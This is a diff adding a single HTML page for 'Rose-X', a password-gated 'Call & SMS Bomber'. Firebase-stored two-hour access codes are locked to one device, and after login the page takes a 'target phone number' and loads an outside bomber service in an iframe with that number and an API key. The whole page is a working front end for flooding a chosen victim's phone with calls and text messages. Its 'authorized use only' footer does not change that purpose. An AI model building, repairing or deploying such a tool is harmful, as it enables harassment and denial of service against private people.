@@ -1,0 +1,757 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Rose-X ⚠️ | Call & SMS Bomber</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Courier New', monospace;
+        }
+        
+        body {
+            background: #0a0a0a;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            overflow: hidden;
+            position: relative;
+        }
+        
+        .matrix-rain {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: 0;
+        }
+        
+        .code {
+            position: absolute;
+            color: #00ff00;
+            font-size: 14px;
+            font-family: 'Courier New', monospace;
+            opacity: 0.7;
+            text-shadow: 0 0 5px #00ff00;
+            animation: fall linear infinite;
+        }
+        
+        @keyframes fall {
+            to {
+                transform: translateY(100vh);
+            }
+        }
+        
+        .container {
+            background: rgba(10, 20, 10, 0.85);
+            border: 1px solid #00ff00;
+            border-radius: 10px;
+            box-shadow: 
+                0 0 20px rgba(0, 255, 0, 0.3),
+                inset 0 0 20px rgba(0, 255, 0, 0.1);
+            width: 100%;
+            max-width: 500px;
+            padding: 30px;
+            text-align: center;
+            position: relative;
+            z-index: 1;
+            backdrop-filter: blur(5px);
+        }
+        
+        .logo {
+            margin-bottom: 25px;
+            position: relative;
+        }
+        
+        .owner-name {
+            color: #ff0066;
+            font-size: 24px;
+            font-weight: bold;
+            margin-bottom: 5px;
+            text-shadow: 0 0 10px #ff0066;
+            letter-spacing: 2px;
+        }
+        
+        .logo h1 {
+            color: #00ff00;
+            font-size: 32px;
+            margin-bottom: 8px;
+            text-shadow: 0 0 10px #00ff00;
+            letter-spacing: 3px;
+        }
+        
+        .logo p {
+            color: #00cc00;
+            font-size: 14px;
+            text-shadow: 0 0 5px #00cc00;
+        }
+        
+        .login-section {
+            margin-bottom: 25px;
+        }
+        
+        .input-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+        
+        .input-group label {
+            display: block;
+            margin-bottom: 10px;
+            color: #00ff00;
+            font-weight: 600;
+            text-shadow: 0 0 5px #00ff00;
+            font-size: 16px;
+        }
+        
+        .input-group input {
+            width: 100%;
+            padding: 15px;
+            background: rgba(0, 20, 0, 0.7);
+            border: 1px solid #00ff00;
+            border-radius: 5px;
+            font-size: 16px;
+            color: #00ff00;
+            transition: all 0.3s;
+            box-shadow: 0 0 10px rgba(0, 255, 0, 0.2);
+        }
+        
+        .input-group input:focus {
+            border-color: #00ff00;
+            outline: none;
+            box-shadow: 0 0 15px rgba(0, 255, 0, 0.5);
+            background: rgba(0, 30, 0, 0.7);
+        }
+        
+        .input-group input::placeholder {
+            color: #009900;
+        }
+        
+        .btn {
+            background: linear-gradient(to right, #00aa00, #00ff00);
+            color: #002200;
+            border: none;
+            padding: 16px 30px;
+            border-radius: 5px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            width: 100%;
+            transition: all 0.3s;
+            box-shadow: 0 0 15px rgba(0, 255, 0, 0.5);
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            margin-bottom: 20px;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 0 20px rgba(0, 255, 0, 0.7);
+        }
+        
+        .btn:active {
+            transform: translateY(1px);
+        }
+        
+        .btn::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.4), transparent);
+            transition: 0.5s;
+        }
+        
+        .btn:hover::before {
+            left: 100%;
+        }
+        
+        .webview-container {
+            display: none;
+            margin-top: 20px;
+            border: 1px solid #00ff00;
+            border-radius: 5px;
+            overflow: hidden;
+            box-shadow: 0 0 15px rgba(0, 255, 0, 0.3);
+            background: rgba(0, 10, 0, 0.9);
+        }
+        
+        .webview-header {
+            background: linear-gradient(to right, #003300, #00aa00);
+            color: #00ff00;
+            padding: 12px 15px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid #00ff00;
+        }
+        
+        .webview-title {
+            font-weight: bold;
+            text-shadow: 0 0 5px #00ff00;
+        }
+        
+        .close-btn {
+            background: rgba(255, 0, 0, 0.3);
+            border: 1px solid #ff0000;
+            color: #ff6666;
+            font-size: 18px;
+            cursor: pointer;
+            width: 30px;
+            height: 30px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.3s;
+            text-shadow: 0 0 5px #ff0000;
+        }
+        
+        .close-btn:hover {
+            background: rgba(255, 0, 0, 0.5);
+            box-shadow: 0 0 10px rgba(255, 0, 0, 0.5);
+        }
+        
+        .webview-frame {
+            width: 100%;
+            height: 300px;
+            border: none;
+            background: white;
+        }
+        
+        .info {
+            margin-top: 25px;
+            padding: 20px;
+            background: rgba(0, 20, 0, 0.5);
+            border: 1px solid #00aa00;
+            border-radius: 5px;
+            font-size: 14px;
+            color: #00cc00;
+            text-align: left;
+            box-shadow: 0 0 10px rgba(0, 255, 0, 0.2);
+        }
+        
+        .info h3 {
+            margin-bottom: 15px;
+            color: #00ff00;
+            text-shadow: 0 0 5px #00ff00;
+            text-align: center;
+            font-size: 18px;
+        }
+        
+        .info ul {
+            padding-left: 20px;
+        }
+        
+        .info li {
+            margin-bottom: 10px;
+            line-height: 1.4;
+        }
+        
+        .footer {
+            margin-top: 20px;
+            color: #009900;
+            font-size: 12px;
+            text-align: center;
+            text-shadow: 0 0 5px #009900;
+        }
+        
+        .loading {
+            display: none;
+            margin: 20px 0;
+        }
+        
+        .spinner {
+            border: 4px solid rgba(0, 255, 0, 0.3);
+            border-left-color: #00ff00;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+            box-shadow: 0 0 10px #00ff00;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        .loading p {
+            color: #00ff00;
+            margin-top: 10px;
+            text-shadow: 0 0 5px #00ff00;
+        }
+        
+        .error-message {
+            display: none;
+            margin-top: 15px;
+            padding: 15px;
+            background: rgba(50, 0, 0, 0.7);
+            border: 1px solid #ff0000;
+            color: #ff6666;
+            border-radius: 5px;
+            font-weight: 500;
+            text-shadow: 0 0 5px #ff0000;
+            box-shadow: 0 0 10px rgba(255, 0, 0, 0.3);
+        }
+        
+        .session-info {
+            background: rgba(0, 30, 0, 0.6);
+            border: 1px solid #00ff00;
+            border-radius: 5px;
+            padding: 15px;
+            margin-bottom: 20px;
+            text-align: center;
+            display: none;
+        }
+        
+        .session-time {
+            color: #00ff00;
+            font-size: 16px;
+            font-weight: bold;
+            margin-bottom: 10px;
+        }
+        
+        .session-warning {
+            color: #ff9900;
+            font-size: 14px;
+        }
+        
+        .pulse {
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0% { opacity: 0.7; }
+            50% { opacity: 1; }
+            100% { opacity: 0.7; }
+        }
+        
+        .glow {
+            text-shadow: 0 0 10px currentColor;
+        }
+        
+        .app-content {
+            display: none;
+        }
+    </style>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+</head>
+<body>
+    <div class="matrix-rain" id="matrixRain"></div>
+    
+    <div class="container">
+        <!-- Login Section -->
+        <div id="loginSection">
+            <div class="logo">
+                <div class="owner-name pulse">Rose-X ⚠️ Owner</div>
+                <h1>ACCESS CONTROL</h1>
+                <p>ENTER 2-HOUR ACCESS PASSWORD</p>
+            </div>
+            
+            <div class="login-section">
+                <div class="input-group">
+                    <label for="accessPassword">ACCESS PASSWORD</label>
+                    <input type="password" id="accessPassword" placeholder="ENTER 2-HOUR ACCESS CODE" autocomplete="off">
+                </div>
+                
+                <button id="loginBtn" class="btn">AUTHENTICATE & PROCEED</button>
+                
+                <div id="loginLoading" class="loading">
+                    <div class="spinner"></div>
+                    <p>VERIFYING CREDENTIALS...</p>
+                </div>
+                
+                <div id="loginError" class="error-message">
+                    ERROR: INVALID OR EXPIRED PASSWORD
+                </div>
+            </div>
+            
+            <div class="info">
+                <h3>ACCESS PROTOCOL</h3>
+                <ul>
+                    <li>ENTER VALID 2-HOUR ACCESS PASSWORD FROM ADMIN</li>
+                    <li>EACH PASSWORD WORKS ON SINGLE DEVICE ONLY</li>
+                    <li>PASSWORD AUTO-EXPIRES AFTER 2 HOURS</li>
+                    <li>CONTACT ADMIN FOR NEW PASSWORDS</li>
+                </ul>
+            </div>
+        </div>
+        
+        <!-- App Content (Hidden until login) -->
+        <div id="appContent" class="app-content">
+            <div class="session-info" id="sessionInfo">
+                <div class="session-time" id="sessionTime">SESSION ACTIVE</div>
+                <div class="session-warning" id="sessionWarning"></div>
+            </div>
+            
+            <div class="logo">
+                <div class="owner-name pulse">Rose-X ⚠️ Owner</div>
+                <h1>CALL & SMS BOMBER</h1>
+                <p>SYSTEM INITIALIZED - READY FOR DEPLOYMENT</p>
+            </div>
+            
+            <div class="input-group">
+                <label for="phoneNumber">TARGET PHONE NUMBER</label>
+                <input type="tel" id="phoneNumber" placeholder="ENTER 10-DIGIT TARGET NUMBER" maxlength="10">
+            </div>
+            
+            <button id="startBtn" class="btn">INITIATE BOMBING SEQUENCE</button>
+            
+            <div id="loading" class="loading">
+                <div class="spinner"></div>
+                <p>CONNECTING TO SERVER NETWORK...</p>
+            </div>
+            
+            <div id="errorMessage" class="error-message">
+                ERROR: INVALID TARGET NUMBER. PLEASE ENTER 10 DIGITS.
+            </div>
+            
+            <div class="webview-container" id="webviewContainer">
+                <div class="webview-header">
+                    <div class="webview-title">BOMBING INTERFACE - ACTIVE</div>
+                    <button class="close-btn" id="closeWebview">×</button>
+                </div>
+                <iframe class="webview-frame" id="webviewFrame" sandbox="allow-scripts allow-forms allow-same-origin"></iframe>
+            </div>
+            
+            <div class="info">
+                <h3>OPERATION PROTOCOL</h3>
+                <ul>
+                    <li>ENTER VALID 10-DIGIT TARGET PHONE NUMBER</li>
+                    <li>INITIATE BOMBING SEQUENCE USING BUTTON</li>
+                    <li>BOMBING INTERFACE WILL ACTIVATE IN SECURE CONTAINER</li>
+                    <li>ALL OPERATIONS ROUTED THROUGH ENCRYPTED SERVER NETWORK</li>
+                    <li>TERMINATE INTERFACE USING × BUTTON AFTER MISSION COMPLETE</li>
+                </ul>
+            </div>
+            
+            <div class="footer">
+                <p>WARNING: FOR AUTHORIZED USE ONLY. ROSE-X ⚠️ NOT RESPONSIBLE FOR UNAUTHORIZED DEPLOYMENT.</p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Firebase configuration
+        const firebaseConfig = {
+            databaseURL: "https://cyber-info-finder-default-rtdb.firebaseio.com/"
+        };
+        
+        // Initialize Firebase
+        firebase.initializeApp(firebaseConfig);
+        const database = firebase.database();
+        
+        // Generate device ID
+        function generateDeviceId() {
+            let deviceId = localStorage.getItem('deviceId');
+            if (!deviceId) {
+                deviceId = 'device_' + Math.random().toString(36).substr(2, 9) + '_' + Date.now();
+                localStorage.setItem('deviceId', deviceId);
+            }
+            return deviceId;
+        }
+        
+        const deviceId = generateDeviceId();
+        let sessionTimer = null;
+        let sessionExpiry = null;
+        
+        // Create matrix rain effect
+        function createMatrixRain() {
+            const characters = '01010101010101010101010101010101ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789$#@%&';
+            const fontSize = 14;
+            const columns = Math.floor(window.innerWidth / fontSize);
+            const matrixRain = document.getElementById('matrixRain');
+            
+            for (let i = 0; i < columns; i++) {
+                const code = document.createElement('div');
+                code.className = 'code';
+                code.style.left = (i * fontSize) + 'px';
+                code.style.animationDuration = (Math.random() * 5 + 3) + 's';
+                code.style.animationDelay = (Math.random() * 5) + 's';
+                code.textContent = characters.charAt(Math.floor(Math.random() * characters.length));
+                matrixRain.appendChild(code);
+            }
+        }
+        
+        // Show error message
+        function showError(message) {
+            const errorDiv = document.getElementById('loginError');
+            errorDiv.textContent = message;
+            errorDiv.style.display = 'block';
+            setTimeout(() => {
+                errorDiv.style.display = 'none';
+            }, 5000);
+        }
+        
+        // Update session timer
+        function updateSessionTimer() {
+            if (!sessionExpiry) return;
+            
+            const now = Date.now();
+            const timeLeft = sessionExpiry - now;
+            
+            if (timeLeft <= 0) {
+                // Session expired
+                logout();
+                return;
+            }
+            
+            const hours = Math.floor(timeLeft / (1000 * 60 * 60));
+            const minutes = Math.floor((timeLeft % (1000 * 60 * 60)) / (1000 * 60));
+            const seconds = Math.floor((timeLeft % (1000 * 60)) / 1000);
+            
+            const sessionTime = document.getElementById('sessionTime');
+            const sessionWarning = document.getElementById('sessionWarning');
+            
+            sessionTime.textContent = `SESSION TIME LEFT: ${hours}h ${minutes}m ${seconds}s`;
+            
+            if (timeLeft < 5 * 60 * 1000) { // Less than 5 minutes
+                sessionWarning.textContent = 'WARNING: SESSION EXPIRING SOON!';
+                sessionWarning.style.color = '#ff0000';
+            } else if (timeLeft < 15 * 60 * 1000) { // Less than 15 minutes
+                sessionWarning.textContent = 'NOTICE: SESSION EXPIRING SOON';
+                sessionWarning.style.color = '#ff9900';
+            } else {
+                sessionWarning.textContent = '';
+            }
+        }
+        
+        // Logout function
+        function logout() {
+            if (sessionTimer) {
+                clearInterval(sessionTimer);
+            }
+            
+            localStorage.removeItem('isLoggedIn');
+            localStorage.removeItem('accessPassword');
+            localStorage.removeItem('sessionExpiry');
+            
+            document.getElementById('loginSection').style.display = 'block';
+            document.getElementById('appContent').style.display = 'none';
+            document.getElementById('sessionInfo').style.display = 'none';
+            document.getElementById('accessPassword').value = '';
+            
+            showError('SESSION EXPIRED: PLEASE LOGIN AGAIN');
+        }
+        
+        // Login function
+        function login() {
+            const password = document.getElementById('accessPassword').value.trim();
+            const loginLoading = document.getElementById('loginLoading');
+            const loginBtn = document.getElementById('loginBtn');
+            
+            if (!password) {
+                showError('ERROR: PLEASE ENTER PASSWORD');
+                return;
+            }
+            
+            loginLoading.style.display = 'block';
+            loginBtn.disabled = true;
+            
+            // Check password in Firebase
+            database.ref('passwords/' + password).once('value')
+                .then((snapshot) => {
+                    loginLoading.style.display = 'none';
+                    loginBtn.disabled = false;
+                    
+                    if (snapshot.exists()) {
+                        const passwordData = snapshot.val();
+                        const now = Date.now();
+                        
+                        // Check if password is expired
+                        if (now > passwordData.expiresAt) {
+                            showError('ERROR: PASSWORD HAS EXPIRED');
+                            // Mark as inactive
+                            database.ref('passwords/' + password).update({
+                                isActive: false
+                            });
+                            return;
+                        }
+                        
+                        // Check if password is active
+                        if (!passwordData.isActive) {
+                            showError('ERROR: PASSWORD IS NOT ACTIVE');
+                            return;
+                        }
+                        
+                        // Check if password is already used by another device
+                        if (passwordData.isUsed && passwordData.usedBy !== deviceId) {
+                            showError('ERROR: PASSWORD ALREADY USED ON ANOTHER DEVICE');
+                            return;
+                        }
+                        
+                        // Mark password as used by this device
+                        database.ref('passwords/' + password).update({
+                            isUsed: true,
+                            usedBy: deviceId,
+                            usedAt: now
+                        }).then(() => {
+                            // Store login session
+                            localStorage.setItem('isLoggedIn', 'true');
+                            localStorage.setItem('accessPassword', password);
+                            localStorage.setItem('sessionExpiry', passwordData.expiresAt);
+                            
+                            sessionExpiry = passwordData.expiresAt;
+                            
+                            // Show app content
+                            document.getElementById('loginSection').style.display = 'none';
+                            document.getElementById('appContent').style.display = 'block';
+                            document.getElementById('sessionInfo').style.display = 'block';
+                            
+                            // Start session timer
+                            updateSessionTimer();
+                            sessionTimer = setInterval(updateSessionTimer, 1000);
+                        });
+                        
+                    } else {
+                        showError('ERROR: INVALID PASSWORD');
+                    }
+                })
+                .catch((error) => {
+                    loginLoading.style.display = 'none';
+                    loginBtn.disabled = false;
+                    showError('ERROR: NETWORK ERROR - PLEASE TRY AGAIN');
+                });
+        }
+        
+        // Check if already logged in
+        function checkLoginStatus() {
+            const isLoggedIn = localStorage.getItem('isLoggedIn');
+            const accessPassword = localStorage.getItem('accessPassword');
+            const storedExpiry = localStorage.getItem('sessionExpiry');
+            
+            if (isLoggedIn === 'true' && accessPassword && storedExpiry) {
+                const now = Date.now();
+                sessionExpiry = parseInt(storedExpiry);
+                
+                if (now < sessionExpiry) {
+                    // Verify password is still valid
+                    database.ref('passwords/' + accessPassword).once('value')
+                        .then((snapshot) => {
+                            if (snapshot.exists()) {
+                                const passwordData = snapshot.val();
+                                if (passwordData.isActive && passwordData.usedBy === deviceId && now < passwordData.expiresAt) {
+                                    document.getElementById('loginSection').style.display = 'none';
+                                    document.getElementById('appContent').style.display = 'block';
+                                    document.getElementById('sessionInfo').style.display = 'block';
+                                    
+                                    // Start session timer
+                                    updateSessionTimer();
+                                    sessionTimer = setInterval(updateSessionTimer, 1000);
+                                } else {
+                                    logout();
+                                }
+                            } else {
+                                logout();
+                            }
+                        })
+                        .catch(() => {
+                            logout();
+                        });
+                } else {
+                    logout();
+                }
+            }
+        }
+        
+        // Bomber app functionality
+        function initBomberApp() {
+            const phoneInput = document.getElementById('phoneNumber');
+            const startBtn = document.getElementById('startBtn');
+            const loading = document.getElementById('loading');
+            const errorMessage = document.getElementById('errorMessage');
+            const webviewContainer = document.getElementById('webviewContainer');
+            const webviewFrame = document.getElementById('webviewFrame');
+            const closeWebview = document.getElementById('closeWebview');
+            
+            // Format phone number input
+            phoneInput.addEventListener('input', function() {
+                this.value = this.value.replace(/\D/g, '');
+                if (this.value.length > 10) {
+                    this.value = this.value.slice(0, 10);
+                }
+            });
+            
+            // Start bombing function
+            startBtn.addEventListener('click', function() {
+                const phoneNumber = phoneInput.value.trim();
+                
+                // Validate phone number
+                if (phoneNumber.length !== 10 || isNaN(phoneNumber)) {
+                    errorMessage.style.display = 'block';
+                    setTimeout(() => {
+                        errorMessage.style.display = 'none';
+                    }, 3000);
+                    return;
+                }
+                
+                // Hide error message if shown
+                errorMessage.style.display = 'none';
+                
+                // Show loading
+                loading.style.display = 'block';
+                webviewContainer.style.display = 'none';
+                
+                // Construct the URL with the phone number
+                const url = `https://unitedcamps.in/bomber/?number=${phoneNumber}&key=JERRY`;
+                
+                // Set the iframe source after a short delay to show loading
+                setTimeout(function() {
+                    webviewFrame.src = url;
+                    
+                    // Hide loading and show webview
+                    loading.style.display = 'none';
+                    webviewContainer.style.display = 'block';
+                    
+                    // Scroll to webview
+                    webviewContainer.scrollIntoView({ behavior: 'smooth' });
+                }, 1500);
+            });
+            
+            // Close webview
+            closeWebview.addEventListener('click', function() {
+                webviewContainer.style.display = 'none';
+                webviewFrame.src = 'about:blank';
+                phoneInput.value = '';
+            });
+            
+            // Allow Enter key to trigger the start button
+            phoneInput.addEventListener('keypress', function(e) {
+                if (e.key === 'Enter') {
+                    startBtn.click();
+                }
+            });
+        }
+        
+        // Initialize
+        document.addEventListener('DOMContentLoaded', function() {
+            createMatrixRain();
+            checkLoginStatus();
+            initBomberApp();
+            
+            // Login button event
+            document.getElementById('loginBtn').addEventListener('click', login);
+            
+            // Enter key for login
+            document.getElementById('accessPassword').addEventListener('keypress', function(e) {
+                if (e.key === 'Enter') {
+                    login();
+                }
+            });
+        });
+    </script>
+</body>
+</html>
